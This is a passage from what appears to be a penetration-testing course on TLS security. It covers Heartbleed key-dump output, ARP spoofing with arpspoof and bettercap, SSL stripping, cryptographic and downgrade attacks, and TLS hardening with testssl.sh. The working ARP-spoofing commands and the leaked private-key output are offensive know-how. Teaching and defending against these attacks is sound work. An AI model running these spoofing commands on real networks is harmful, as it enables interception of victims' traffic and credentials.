+14:08:06 [main] INFO : HeartbleedAttacker - d = 1961391550192174127854684761415140674140381096157611421923482815353839447906452436397099162486283558928399267456646609537561226342102612904131135258532032161392920169748142579239115953999929815490665897743041662336421626867588031034504780435991896574914337940940268072051851240402273209187816064979168080108383356481131556979566709195737446338547675938555665859789198019136040137412716814002049981359369138526526817557650718010035573378917223039654710964662857747174680807925831296552386187065466612347839787065938131358463435037694502572759856067039756996486881968097596399789446855164947300730289908804137137552209
+14:08:06 [main] INFO : HeartbleedAttacker - Encoded private key: 
+-----BEGIN RSA PRIVATE KEY-----
+MIIEpAIBAAKCAQEAll0Vwr1LOSaW/XoEER3qtS/6Lz/nnvUDcEbCfBOvqtZfVzwV
+BtQlWg65SKkIIl3/OJHTWvBQbflmFl0PsLImEZTQ5sQDehfE1tc4ITaBp042z38h
+oc0dphhniRPAXKECuel+iv4t1hIFXp8w5p8wTcNHtSehZpma3PE3ZzrwdFW0zPI5
+wrYKCiOotDskKqbOGp1vPs14cSPBZAiCg9MDfPxmW1ww+uAj7BomWiI+EjEzieXk
+dq2RMmjV0zAuV9Hx4nnBXSfVFPkO9lDstE+rzKoee/Y5y0WSjxJpdToktei/U5lK
+KO8O/wOfPeajI+4XwGibISDZFoWxj0UDxQhz2QIDAQABAoIBAA+JhtocnU1Gg4ul
+tA3gvYQDdSK0w8ZVIwnTBf20Ow64IBnvh2yxNzrbEqJDdSe39sttph1bf7QddUMS
+UrC7d9uRORTfZEyVcC2TB6XG8BbNqjQ+usbxXwLuuqQbemEX8iQr0HukUDAypINm
+h7MM9/zRFPPPKIpljO8Prd3o5TfgCsZZzgi+Ffp0pD3hJVjwq+xUEbf5bkaKj9WR
+KKcFsWmhQWPh0wSdOxXgCXmrbCPQvY3LaU6X0w2ab2g/HubCrw7GxaR8FJLIc9HX
+B/d3Qd6xgCLPq6+06LKNPtbANM99YIjszgiPLCXaeWQPdzONTqSV9STVYYXXVSES
+NuShO1ECgYEAxcCFRVOmmXQxj8GXXG1tv1wD0vn7DUYAciIOtBRasiQDDLzulJBl
+pc1wrYFLdAQrXFAhU5i333c7uig+OafW5GzV56qbm1FNakziOXqMZrOK6a2J+ZRq
+H7NlK22F9YM8EDLIte/BSnc3S0LlSjV1zTOMtiAJft+qaM1BiJ+8gwMCgYEAwqc+
+XgivntX1xpgDEoJ6C665IthI4gV0a4d+yb21Y/jasPnKCtvgkkO96PshRJB8CS49
+RCCZ2Nc+wvTxYhfNeCjBeMykYR9D9yLl7+sC4RLyMI+GxQA/Yj7MMB5r7BJiSZQj
+VKnJCNbIRh/eS1wUG00GeHsF38NMlH/O3GsACPMCgYEAlIqEkQrAvcv13pIAbEEW
+iwNHLBbyaYoHk7PZb5NKfT1nvQ29+IJumBi1Zt8UGlV3bKQUJIM2uvkJOFA6TXyx
+gmvuUVJqCEUN7adK1voitJJw6g6c8Yh2HtHWUMS4Ny8Y0uISufcaLiFWu4XITfHS
+Rw1NyRBPkanYi1iCvWmfZJkCgYEAoMIY2vZXfFl+UtaGawoBG5bgZau0fZ49qPTN
+PHYF0ZvbmR+iwlcXYBS8SiblMcgV+EsM5C/8fz49IivDEt1PnzYhms9/zopQylEz
+D3LK/PF1va87gYWT02LDpdXqEZyZOeUzTJ+wXTFtU6TMJPbV0DpL5sLLdiLIIzhu
+slFYRQsCgYAyXODgQLUM9SGqMpRozAu8G1vfTJupBwSC/oofP8fp7VPCVP7WIQaT
+iLQoxXSZoJ+hXF3eBWPDWQ2BVsx57zluBN595MLOWvr5mJWsSlVjA3/wm9TvOkDa
+YKxxHU+cgQ6NUBkMqrKlr1yLX4g4niq71Nrev8j+N1yyR0JRJoCGZg==
+-----END RSA PRIVATE KEY-----
+</code></pre></div><h4>Prevention</h4>
+<p>Preventing the Heartbleed bug is relatively easy, as it is a bug specific to the OpenSSL library. Therefore, it is only necessary to ensure that a web server does not run a vulnerable version of OpenSSL. Vulnerable versions are <code>OpenSSL 1.0.1 through 1.0.1f</code>.</p>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>SSL Stripping<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Instead of attacking TLS directly, an attacker can also attempt to force a victim to avoid using HTTPS altogether and instead fall back to the unencrypted, insecure HTTP. This can be achieved with an <code>SSL Stripping</code> attack (or <code>HTTP downgrade</code> attack). To execute such an attack, the attacker must be in a <code>Man-in-the-Middle (MitM)</code> position, meaning the attacker can intercept and inject messages between the client and server.</p>
+<hr>
+<h2 id="section-11-h2-1" class="anchored">ARP Spoofing</h2>
+<p>The <code>Address Resolution Protocol (ARP)</code> is responsible for resolving physical addresses (such as MAC addresses) from network addresses (such as IP addresses). ARP poisoning or ARP spoofing is an attack that manipulates the normal ARP process to obtain a MitM position.</p>
+<p>If two computers in a local network want to communicate, they need to know each other's MAC addresses. While they can obtain their corresponding IP addresses via DNS, ARP is responsible for obtaining the MAC addresses. Let's look at an example to illustrate better how ARP works on a fundamental level:</p>
+<p>Let's assume computer A wants to send a packet to computer B, both of which are in the same local network. Computer A knows that computer B has the IP address <code>192.168.178.2</code>. To obtain its MAC address, computer A broadcasts an ARP request message in the local network. This request basically corresponds to the question: <code>Who is 192.168.178.2?</code>. Since it is a broadcast, all computers on the local network receive this message, including computer B. Computer B then responds with an ARP response message, containing its IP address and MAC address. This corresponds to the message: <code>I'm 192.168.178.2 and my MAC address is AA:BB:CC:DD:EE:FF</code>. Computer A can then use the MAC address to transmit the packet to computer B. A will then store the IP and MAC address pair in a local cache to avoid resending the same request if A wants to transmit more data to B.</p>
+<p>In ARP spoofing, an attacker sends a forged ARP response message to an ARP request message intended for a different target. By doing so, the attacker impersonates the target. The victim stores the attacker's MAC address in its ARP cache instead of the intended target's MAC address. As a result, the victim transmits all data intended for the target to the attacker, who now occupies a MitM position between the victim and the target. ARP spoofing attacks can be challenging to detect because they do not involve changes to the network infrastructure or devices themselves.</p>
+<p>We can run an ARP spoof attack using the <code>arpspoof</code> command from the <code>dsniff</code> package, which can be installed from the package manager. Afterward, we need to enable IP forwarding:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install dsniff
+sysctl -w net.ipv4.ip_forward=1
+</code></pre></div><p>The tool needs to be run as root. We have to specify the network interface and the IP address we want to impersonate. Let's assume we want to fool the Docker container at <code>172.17.0.4</code> into thinking that we (running at <code>172.17.0.1</code>) are the host <code>172.17.0.5</code>. We can spoof the ARP response by running:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo arpspoof -i docker0 -t 172.17.0.4 172.17.0.5   # tell the victim we are the host
+sudo arpspoof -i docker0 -t 172.17.0.5 172.17.0.4   # tell the host we are the victim
+</code></pre></div><p>With this command, we periodically broadcast ARP responses saying that we are <code>172.17.0.5</code>. If the victim Docker container now attempts to contact the impersonated host at <code>172.17.0.5</code>, we have successfully spoofed the ARP request and fooled the victim into thinking we are the host. We can verify this by showing the ARP cache on the victim using the <code>arp</code> command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">arp
+
+Address                  HWtype  HWaddress           Flags Mask            Iface
+172.17.0.1               ether   02:42:d4:13:6f:40   C                     eth0
+172.17.0.5               ether   02:42:d4:13:6f:40   C                     eth0
+</code></pre></div><p>We can see that the attack was successful because the cached MAC address of <code>172.17.0.5</code> is actually our MAC address. In Wireshark, the attack looks like this:</p>
+<p><img class="md-image" src="../../assets/media/95/9506dae4f5d2642a.webp" alt="Network packet capture showing ARP protocol communication. Source addresses query and respond to &quot;Who has 172.17.0.5?&quot; with broadcast messages." width="1348" height="121" loading="lazy" decoding="async" data-full="../../assets/media/95/9506dae4f5d2642a.webp" data-caption="Network packet capture showing ARP protocol communication. Source addresses query and respond to &quot;Who has 172.17.0.5?&quot; with broadcast messages."></p>
+<p>Another tool for running an ARP spoofing attack is <a href="https://github.com/bettercap/bettercap" target="_blank" rel="noopener noreferrer">bettercap</a>. We can run it in a Docker container like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">docker run -it --privileged --net=host bettercap/bettercap --version
+
+bettercap v2.32.0 (built for linux amd64 with go1.16.4)
+</code></pre></div><p>Let's look at an example similar to the dsniff example above. Since we are going to attack another Docker container, we can drop the <code>--privileged --net=host</code> arguments. First, we are going to start an interactive bettercap shell:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">docker run -it  bettercap/bettercap
+
+bettercap v2.32.0 (built for linux amd64 with go1.16.4) [type 'help' for a list of commands]   
+172.17.0.0/16 &gt; 172.17.0.2  »
+</code></pre></div><p>Again, our target is running at <code>172.17.0.4</code>. Bettercap excludes internal IP addresses by default; therefore, we need to set an additional option. We can do that and start the ARP spoofer like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">172.17.0.0/16 &gt; 172.17.0.2  » set arp.spoof.targets 172.17.0.4
+172.17.0.0/16 &gt; 172.17.0.2  » set arp.spoof.internal true
+172.17.0.0/16 &gt; 172.17.0.2  » arp.spoof on
+172.17.0.0/16 &gt; 172.17.0.2  » [13:23:19] [sys.log] [war] arp.spoof arp spoofer started targeting 65534 possible network neighbours of 1 targets.
+</code></pre></div><p>The output indicates that bettercap now spoofs all IP addresses in the target network of <code>172.17.0.0/16</code>. A quick look at the traffic in Wireshark confirms this. We can see that bettercap sends spoofed ARP responses to the victim for all IP addresses in the target range. This is done over and over again to find the correct timing to poison the victim's ARP cache:</p>
+<p><img class="md-image" src="../../assets/media/99/995cc8faa043f661.webp" alt="Network packet capture showing ARP protocol communication. Source and destination addresses confirm IP addresses like 172.17.0.2 to 172.17.0.9." width="1600" height="122" loading="lazy" decoding="async" data-full="../../assets/media/99/995cc8faa043f661.webp" data-caption="Network packet capture showing ARP protocol communication. Source and destination addresses confirm IP addresses like 172.17.0.2 to 172.17.0.9."></p>
+<p>Lastly, let's examine the impact it has on our victim. Before we started the ARP spoofing attack, our victim's ARP cache looked like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">arp
+
+Address                  HWtype  HWaddress           Flags Mask            Iface
+172.17.0.1               ether   02:42:0e:65:ef:ce   C                     eth0
+</code></pre></div><p>After starting the attack, it has changed:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">arp
+
+Address                  HWtype  HWaddress           Flags Mask            Iface
+172.17.0.1               ether   02:42:ac:11:00:02   C                     eth0
+172.17.0.2               ether   02:42:ac:11:00:02   C                     eth0
+</code></pre></div><p>We can see that the MAC address associated with <code>172.17.0.1</code> has changed and now points to our attacker's machine at <code>172.17.0.2</code>; thus, we have successfully poisoned the victim's ARP cache. Furthermore, after stopping the attack in bettercap with <code>arp.spoof off</code>, bettercap automatically restores the victim's poisoned ARP cache to the previous state such that no further clean-up is required:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">arp
+
+Address                  HWtype  HWaddress           Flags Mask            Iface
+172.17.0.1               ether   02:42:0e:65:ef:ce   C                     eth0
+172.17.0.2               ether   02:42:ac:11:00:02   C                     eth0
+</code></pre></div><hr>
+<h2 id="section-11-h2-2" class="anchored">SSL Stripping Attack</h2>
+<p>After obtaining a MitM position, an attacker might be able to execute an SSL stripping attack to prevent the victim from establishing a secure TLS connection with the target web server. Instead, the victim is forced to use an insecure HTTP connection that is unencrypted. Since the attacker is in a MitM position, he can read and manipulate all data transmitted by the victim.</p>
+<p>However, simply holding a MitM position and forwarding all data between the victim and the web server is not sufficient. Most web servers redirect HTTP requests to HTTPS to ensure that only encrypted communication occurs. In this case, the attacker would be unable to access the encrypted messages once the TLS session is established. We can see an example of such an HTTPS redirect for <code>hackthebox.com</code> here:</p>
+<p><img class="md-image" src="../../assets/media/07/07af80e33d959634.webp" alt="HTTP request and response details. Request: GET / HTTP/1.1, host hackthebox.com, user-agent details. Response: HTTP/1.1 301 Moved Permanently, location https://hackthebox.com/, server Cloudflare." width="1600" height="282" loading="lazy" decoding="async" data-full="../../assets/media/07/07af80e33d959634.webp" data-caption="HTTP request and response details. Request: GET / HTTP/1.1, host hackthebox.com, user-agent details. Response: HTTP/1.1 301 Moved Permanently, location https://hackthebox.com/, server Cloudflare."></p>
+<p>In an SSL Stripping attack, the MitM attacker forwards the victim's initial HTTP request to the intended web server. The web server responds with a redirect to HTTPS. Instead of forwarding this response, the attacker establishes the HTTPS connection to the web server himself. After doing so, the attacker accesses the resource the victim requested over his own HTTPS connection and transmits it to the victim over plain HTTP. Thus, there are essentially two separate connections: an HTTP connection from the victim to the attacker, and an HTTPS connection from the attacker to the web server. From the web server's perspective, all requests arrive via a TLS-encrypted tunnel. Thus, the connection is secure. However, the victim communicates with the attacker over unencrypted HTTP, allowing the attacker to access all sensitive information the victim transmits, including potential credentials or payment details.</p>
+<hr>
+<h2 id="section-11-h2-3" class="anchored">Prevention</h2>
+<p>The HTTP Header <code>Strict-Transport-Security</code> (HSTS) can be used to prevent SSL Stripping attacks. This header tells the browser that the target site should only be accessed through HTTPS. Any attempt to access the site via HTTP is either rejected by the browser or automatically changed to HTTPS, preventing SSL Stripping attacks on all websites that have been visited at least once in the past.</p>
+<p>HSTS does not prevent attacks when visiting a site for the first time. This initial connection can still be sent via insecure HTTP, leaving the door open for an SSL Stripping attack. However, there is an unofficial <a href="https://hstspreload.org/" target="_blank" rel="noopener noreferrer">HSTS Preload Service</a> operated by Google that many popular web browsers use to connect to a website over HTTPS even when visiting it for the first time.</p>
+<p>The HSTS header is set to a value in seconds. This is the time the browser should store that the site can only be accessed via HTTPS. For instance, when accessing <code>https://www.google.com</code>, we receive the following response:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-meta">HTTP/2</span> <span class="hljs-number">200</span> OK
+<span class="hljs-attribute">Date</span><span class="hljs-punctuation">: </span>Thu, 29 Dec 2022 15:15:38 GMT
+<span class="hljs-attribute">Expires</span><span class="hljs-punctuation">: </span>-1
+<span class="hljs-attribute">Cache-Control</span><span class="hljs-punctuation">: </span>private, max-age=0
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>text/html; charset=UTF-8
+<span class="hljs-attribute">Strict-Transport-Security</span><span class="hljs-punctuation">: </span>max-age=31536000
+
+<span class="language-apache"><span class="hljs-section">&lt;SNIP&gt;</span>
+</span></code></pre></div><p>We can see the HSTS header in the response. It is set to <code>31536000</code> seconds, which is exactly one year. After accessing the website for the first time, all HTTP access is prevented for an entire year.</p>
+<p>Additionally, websites can protect subdomains with the <code>includeSubDomains</code> directive. This tells the web browser to automatically connect to all subdomains using HTTPS, even if they have not been visited before. An example could look like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-meta">HTTP/2</span> <span class="hljs-number">200</span> OK
+<span class="hljs-attribute">Date</span><span class="hljs-punctuation">: </span>Thu, 29 Dec 2022 15:15:38 GMT
+<span class="hljs-attribute">Expires</span><span class="hljs-punctuation">: </span>-1
+<span class="hljs-attribute">Cache-Control</span><span class="hljs-punctuation">: </span>private, max-age=0
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>text/html; charset=UTF-8
+<span class="hljs-attribute">Strict-Transport-Security</span><span class="hljs-punctuation">: </span>max-age=31536000; includeSubDomains
+
+<span class="language-apache"><span class="hljs-section">&lt;SNIP&gt;</span>
+</span></code></pre></div></div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Cryptographic Attacks<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Apart from the padding oracle and compression-based attacks on TLS, some attacks target the cryptographic algorithms directly. For the sake of completeness, let us briefly discuss three such attacks here.</p>
+<hr>
+<h2 id="section-12-h2-1" class="anchored">LUCKY13 Attack</h2>
+<p>The <a href="https://www.ieee-security.org/TC/SP2013/papers/4977a526.pdf" target="_blank" rel="noopener noreferrer">Lucky13 attack</a> was reported in 2013 and exploits a timing difference in the MAC stage when the CBC mode is used. It is similar to padding oracle attacks. To prevent padding oracle attacks, TLS servers do not leak a verbose error message when the padding is incorrect. Additionally, the server computes a MAC even if the padding was incorrect to avoid detectable timing differences that could enable padding oracle attacks. The Lucky13 attack exploits the fact that this MAC computation also includes the incorrect padding bytes, which can make it slightly slower in some cases. This subtle timing difference can be enough to reveal whether the padding was valid, potentially leading to full plaintext recovery. This attack was patched by most libraries in 2013, but variants have resurfaced repeatedly since. The most important countermeasure against Lucky13 and its variants is to prefer <code>AEAD</code> cipher suites over those using <code>CBC</code> mode.</p>
+<hr>
+<h2 id="section-12-h2-2" class="anchored">SWEET32 Attack</h2>
+<p><a href="https://sweet32.info/" target="_blank" rel="noopener noreferrer">Sweet32</a> is a <code>birthday attack</code> against the block ciphers in TLS. The goal of birthday attacks is to find a collision in block ciphers with short block lengths, such as 64 bit. Older TLS versions use such block ciphers, for instance, <code>Triple-DES</code>. To successfully find a collision, an attacker needs to capture hundreds of gigabytes of traffic, which can take multiple days. The TLS connection must remain alive for the duration of the attack. The attack was reported in 2016, and the best countermeasure is to use TLS 1.3, as it eliminates all weak block ciphers with short block lengths.</p>
+<hr>
+<h2 id="section-12-h2-3" class="anchored">FREAK Attack</h2>
+<p>The <a href="https://freakattack.com/" target="_blank" rel="noopener noreferrer">Factoring RSA Export Keys (FREAK)</a> attack exploits weak encryption that was supported in older TLS versions. SSL 3.0 and TLS 1.0 included <code>export</code> cipher suites. These cipher suites are deliberately weak to comply with US export regulations that restricted the export of strong cryptographic software. Since these algorithms were already considered weak in the 1990s, they can be easily broken today due to their short key lengths. FREAK itself is fundamentally a client-side flaw that exposed vulnerable clients to accepting an <code>EXPORT</code> cipher suite even though they never offered one. A MitM attacker could manipulate the handshake, tricking the server into believing the client requested an <code>EXPORT</code> cipher suite and a vulnerable client would subsequently accept it. Servers vulnerable to the FREAK attack still support <code>RSA_EXPORT</code> cipher suites, which are weak by today's standards and can be broken. To prevent exploitation of FREAK, servers must not offer any <code>EXPORT</code> cipher suites. Vulnerable clients received patches to FREAK.</p>
+</div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Downgrade Attacks<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Instead of targeting the more secure, later versions of TLS, the goal of downgrade attacks is to force a victim to use insecure configurations of TLS. That can either be an older, potentially weaker version of TLS or a flawed cipher suite. After successfully conducting a downgrade attack, an attacker can then focus on breaking the weaker configuration forced upon the client in a second attack step.</p>
+<p>More specifically, downgrade vulnerabilities arise when TLS servers support multiple TLS versions, enabling older clients that do not support the latest TLS version to communicate with the server as well. An attacker can potentially exploit this to force even clients that support the latest TLS version to downgrade to an older, less secure TLS version.</p>
+<hr>
+<h2 id="section-13-h2-1" class="anchored">Cipher Suite Rollback</h2>
+<p>Cipher suite rollback attacks target SSL 2.0. That is because the list of cipher suites transmitted by the client and server during the handshake is not integrity-protected with a MAC. It is therefore possible for a MitM attacker to intercept the <code>ClientHello</code> message and alter the list of cipher suites in such a way that a weak cipher suite is chosen, for instance by providing only export cipher suites. He can then forward the handshake message along, and the handshake will proceed as usual. The connection established between the client and server will then use a weak cipher suite that the attacker can break.
+SSL 3.0 and all TLS versions protect against cipher suite rollback attacks by including the list of cipher suites in the MAC of the handshake's final message, thereby providing integrity protection. That way, changes made by a MitM attacker are detected before the handshake is concluded, leading to an alert and a failed connection establishment.</p>
+<hr>
+<h2 id="section-13-h2-2" class="anchored">TLS Downgrade Attacks</h2>
+<p>The target of TLS downgrade attacks is to force the client to use an older and potentially weaker TLS version for the connection with a server. A MitM attacker can achieve downgrade attacks by continuously interfering in the TLS handshake and dropping packets, resulting in a handshake failure. After a few failed handshake attempts for TLS 1.2, older browsers may fall back to TLS 1.1 for establishing the connection. The attacker can repeat this process until the victim's browser attempts to establish a connection using the desired TLS version.</p>
+<p>Exploits for attacks like POODLE and FREAK utilize a downgrade attack as part of their attack chain to target servers running secure TLS versions that still support older, vulnerable TLS versions such as SSL 3.0. To prevent downgrade attacks entirely, support for old TLS versions should be removed completely.</p>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Testing TLS Configuration<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>TLS provides confidentiality, integrity, and authenticity if used correctly. When conducting penetration tests on a web server, it is crucial to assess the TLS configuration. If TLS is misconfigured, there is not only a risk to the server but also to all clients establishing TLS sessions with that server. Therefore, a web server should always be configured according to the latest TLS best practices to provide the maximum amount of security for all clients.</p>
+<hr>
+<h2 id="section-14-h2-1" class="anchored">Key Management Best Practices</h2>
+<p>Before jumping into some TLS best practices, let's first discuss some general key management best practices that should be followed whenever cryptographic algorithms are used. We will only discuss this briefly here. For more details, have a look at the <a href="https://nvlpubs.nist.gov/nistpubs/SpecialPublications/NIST.SP.800-57pt1r5.pdf" target="_blank" rel="noopener noreferrer">NIST best practices</a>.</p>
+<p>The first thing to keep in mind is that each key should only be used for a single use case, which can either be encryption, signing, authentication, or something else entirely. Using a single key for a single purpose limits the impact of a potential key compromise, as an attacker is limited to the use case for which the key is dedicated.</p>
+<p>Additionally, it is important to define <code>cryptoperiods</code> after which keys expire and are no longer in use. This limits the exposure of a single key and ensures a limited timeframe for computationally intensive attacks, such as cryptoanalysis or brute-force attacks. After a key is compromised, it should immediately be treated as deprecated and replaced.</p>
+<p>There are, of course, a lot more things to keep in mind when it comes to using cryptography correctly. However, these are among the most important ones. Here is a short list of additional things to keep in mind:</p>
+<ul>
+<li>Ensure the existence of complete documentation of the key management processes</li>
+<li>Ensure the key generation process generates strong keys</li>
+<li>Ensure keys are not stored unencrypted</li>
+<li>Ensure that expired, weakened, or compromised keys are replaced and not used anymore</li>
+<li>Ensure that cryptographic keys are stored in a different location than the data it is used on</li>
+<li>Ensure that no hardcoded cryptographic keys are used</li>
+<li>Ensure that no custom cryptographic algorithms are used, but only state-of-the-art and known good algorithms that are considered secure</li>
+<li>Ensure that encryption at rest and encryption in transit are used whenever possible</li>
+</ul>
+<hr>
+<h2 id="section-14-h2-2" class="anchored">TLS Versions</h2>
+<p>Generally, only TLS 1.2 and TLS 1.3 should be offered. TLS 1.0 and 1.1 are considered deprecated and should never be offered. Similarly, SSL 2.0 and SSL 3.0 are completely broken and should not be offered under any circumstances.</p>
+<p>We can configure the supported TLS versions in Apache in the <code>ssl.conf</code> file:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">SSLProtocol <span class="hljs-attr">-all</span> +TLSv1.2 +TLSv1.3
+</code></pre></div><p>The same configuration in Nginx's config file looks like this:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">ssl_protocols TLSv1.2 TLSv1.3;
+</code></pre></div><hr>
+<h2 id="section-14-h2-3" class="anchored">Cipher Suites</h2>
+<p>After the TLS version, the cipher suite is the most essential configuration for the session, as it determines all the cryptographic algorithms used. Therefore, servers ideally should only offer the most secure cipher suites. However, this is infeasible in some scenarios, as not all clients support strong cipher suites. Therefore, weaker cipher suites must be supported to allow legacy clients to use the service. Otherwise, these clients would be locked out from using the service as they are unable to establish a TLS connection with the server. However, these scenarios are rare in practice and supporting weak cipher suites is almost always a misconfiguration.</p>
+<p>However, some rules of thumb should be followed when it comes to cipher suites:</p>
+<ul>
+<li>do not offer any <code>NULL</code> cipher suites that do not offer encryption</li>
+<li>do not offer any <code>EXPORT</code> cipher suites that only offer weak encryption</li>
+<li>preferably use cipher suites that offer PFS. These are all TLS 1.3 cipher suites, and the <code>ECDHE</code> and <code>DHE</code> cipher suites in TLS 1.2</li>
+<li>preferably use cipher suites in <code>GCM</code> mode over cipher suites in <code>CBC</code> mode</li>
+</ul>
+<p>We can configure the offered cipher suites in Apache to strong cipher suites in the <code>ssl.conf</code> file by specifying an explicit list of cipher suites in preferred order:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash"><span class="hljs-comment"># TLS 1.2</span>
+SSLCipherSuite ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:ECDHE-ECDSA-AES256-GCM-SHA384:ECDHE-RSA-AES256-GCM-SHA384:ECDHE-ECDSA-CHACHA20-POLY1305:ECDHE-RSA-CHACHA20-POLY1305:DHE-RSA-AES128-GCM-SHA256:DHE-RSA-AES256-GCM-SHA384:DHE-RSA-CHACHA20-POLY1305
+
+<span class="hljs-comment"># TLS 1.3</span>
+SSLCipherSuite TLSv1.3 TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256
+</code></pre></div><p>The same configuration in Nginx's config file looks like this:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash"><span class="hljs-comment"># TLS 1.2</span>
+ssl_ciphers ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:ECDHE-ECDSA-AES256-GCM-SHA384:ECDHE-RSA-AES256-GCM-SHA384:ECDHE-ECDSA-CHACHA20-POLY1305:ECDHE-RSA-CHACHA20-POLY1305:DHE-RSA-AES128-GCM-SHA256:DHE-RSA-AES256-GCM-SHA384:DHE-RSA-CHACHA20-POLY1305;
+
+<span class="hljs-comment"># TLS 1.3</span>
+ssl_conf_command Ciphersuites TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256;
+</code></pre></div><hr>
+<h2 id="section-14-h2-4" class="anchored">Best Practices &amp; Tools</h2>
+<p>To assess the TLS configuration of a web server and determine whether the server is vulnerable to any common TLS vulnerabilities, the tool <a href="https://github.com/testssl/testssl.sh" target="_blank" rel="noopener noreferrer">testssl.sh</a> can be used. It can be downloaded from GitHub:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone --depth 1 https://github.com/drwetter/testssl.sh.git
+cd testssl.sh/
+</code></pre></div><p>We can run all default tests against a server by just specifying the URL:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bash testssl.sh https://hackthebox.com
+
+&lt;SNIP&gt;
+
+ Testing protocols via sockets except NPN+ALPN 
+
+ SSLv2      not offered (OK)
+ SSLv3      not offered (OK)
+ TLS 1      offered (deprecated)
+ TLS 1.1    offered (deprecated)
+ TLS 1.2    offered (OK)
+ TLS 1.3    offered (OK): final
+ NPN/SPDY   h2, http/1.1 (advertised)
+ ALPN/HTTP2 h2, http/1.1 (offered)
+
+ Testing cipher categories 
+
+ NULL ciphers (no encryption)                      not offered (OK)
+ Anonymous NULL Ciphers (no authentication)        not offered (OK)
+ Export ciphers (w/o ADH+NULL)                     not offered (OK)
+ LOW: 64 Bit + DES, RC[2,4], MD5 (w/o export)      not offered (OK)
+ Triple DES Ciphers / IDEA                         offered
+ Obsoleted CBC ciphers (AES, ARIA etc.)            offered
+ Strong encryption (AEAD ciphers) with no FS       offered (OK)
+ Forward Secrecy strong encryption (AEAD ciphers)  offered (OK)
+
+&lt;SNIP&gt;
+
+  Server Certificate #1
+   Signature Algorithm          SHA256 with RSA
+   Server key size              RSA 2048 bits (exponent is 65537)
+   Server key usage             Digital Signature, Key Encipherment
+   Server extended key usage    TLS Web Server Authentication, TLS Web Client Authentication
+   Serial                       041068326595F10235DB8C1A08635245212F (OK: length 18)
+   Fingerprints                 SHA1 0405C0130A0579A80F0FAB7E23443A4A0B16129C
+                                SHA256 BCE478826AAC55381D60B520FEB1A20B086554B1A50D88CB8DD9F47030737ABE
+   Common Name (CN)             *.enterprise.hackthebox.com  (request w/o SNI didn't succeed)
+   subjectAltName (SAN)         *.enterprise.hackthebox.com hackthebox.com 
+   Trust (hostname)             Ok via SAN (SNI mandatory)
+   Chain of trust               Ok   
+   EV cert (experimental)       no 
+   Certificate Validity (UTC)   86 &gt;= 30 days (2022-12-26 14:27 --&gt; 2023-03-26 14:27)
+
+&lt;SNIP&gt;
+
+ Testing vulnerabilities 
+
+ Heartbleed (CVE-2014-0160)                not vulnerable (OK), no heartbeat extension
+ CCS (CVE-2014-0224)                       not vulnerable (OK)
+ Ticketbleed (CVE-2016-9244), experiment. not vulnerable (OK), no session tickets
+ ROBOT                                     not vulnerable (OK)
